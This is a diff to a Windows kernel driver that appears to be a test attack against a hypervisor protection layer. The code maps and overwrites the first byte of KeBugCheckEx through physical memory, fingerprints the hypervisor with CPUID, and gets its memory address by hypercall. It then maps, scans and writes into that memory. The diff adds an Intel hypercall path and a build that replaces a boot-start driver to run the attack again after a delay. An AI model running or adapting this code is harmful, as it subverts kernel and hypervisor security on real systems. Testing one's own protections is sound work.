@@ -9,18 +9,19 @@ int _snprintf(char*,size_t,const char*,...);
 #define LOG(...) do{char b_[160];_snprintf(b_,159,__VA_ARGS__);b_[159]=0;say(b_);}while(0)
 void poke(volatile unsigned char*,unsigned char);
 unsigned long long ask(unsigned long long);
-asm(".globl ask\nask: vmmcall\n ret\n");
+asm(".globl ask\nask: vmmcall\n ret\n.globl ask2\nask2: vmcall\n ret\n");
+unsigned long long ask2(unsigned long long);
 asm(".globl poke\npoke: mov %dl,%al\n mov %al,(%rcx)\n ret\n");
-NTSTATUS NTAPI DriverEntry(PDRIVER_OBJECT d,PUNICODE_STRING r)
+static NTSTATUS attack(void)
 {
-    UNICODE_STRING n; volatile unsigned char*p,*m; unsigned char o,now; (void)d;(void)r;
+    UNICODE_STRING n; volatile unsigned char*p,*m; unsigned char o,now;
     RtlInitUnicodeString(&n,L"KeBugCheckEx"); p=MmGetSystemRoutineAddress(&n);
     m=MmMapIoSpace(MmGetPhysicalAddress((void*)p),16,MmCached); if(!m){LOG("[NASTY] no mapping\r\n");return STATUS_UNSUCCESSFUL;}
     o=*p; poke(m,0xC3); now=*p;
     LOG("[NASTY] kernel byte was %02x, I wrote c3, now it's %02x: %s\r\n",o,now,now==0xC3?"I GOT IN":"I was STOPPED");
     if(now!=o) poke(m,o);
     {int q[4]; asm volatile("cpuid":"=a"(q[0]),"=b"(q[1]),"=c"(q[2]),"=d"(q[3]):"a"(0x40000000),"c"(0)); if(q[1]==0x4F776150){   /* the shield is up: go for its own memory */
-        PHYSICAL_ADDRESS a; volatile unsigned char*s; unsigned long long k,z=0,size=4*1024*1024; a.QuadPart=ask(0x50415706ULL);
+        PHYSICAL_ADDRESS a; volatile unsigned char*s; unsigned long long k,z=0,size=4*1024*1024; int w[4]; asm volatile("cpuid":"=a"(w[0]),"=b"(w[1]),"=c"(w[2]),"=d"(w[3]):"a"(0)); a.QuadPart=w[1]==0x756E6547?ask2(0x50415706ULL):ask(0x50415706ULL);
         s=MmMapIoSpace(a,size,MmCached); if(!s) LOG("[NASTY] no mapping of the shield\r\n"); else {
             for(k=0;k<size;k++) z+=s[k]!=0;
             poke(s+0x1000,0xCC); LOG("[NASTY] looked through 4 MB of the shield: %u bytes that aren't zero; after writing: %02x\r\n",(unsigned)z,s[0x1000]);
@@ -28,3 +29,10 @@ NTSTATUS NTAPI DriverEntry(PDRIVER_OBJECT d,PUNICODE_STRING r)
     }}
     MmUnmapIoSpace((void*)m,16); return STATUS_UNSUCCESSFUL;
 }
+#ifdef LATER    /* for a disc where this takes the place of a driver that starts with the system */
+static void NTAPI later(void*x){LARGE_INTEGER t;(void)x;t.QuadPart=-5*10000000LL;KeDelayExecutionThread(KernelMode,FALSE,&t);attack();PsTerminateSystemThread(0);}
+NTSTATUS NTAPI DriverEntry(PDRIVER_OBJECT d,PUNICODE_STRING r)
+{HANDLE h;(void)d;(void)r;attack();if(NT_SUCCESS(PsCreateSystemThread(&h,THREAD_ALL_ACCESS,0,0,0,(void*)later,0)))ZwClose(h);return 0;}
+#else
+NTSTATUS NTAPI DriverEntry(PDRIVER_OBJECT d,PUNICODE_STRING r){(void)d;(void)r;return attack();}
+#endif
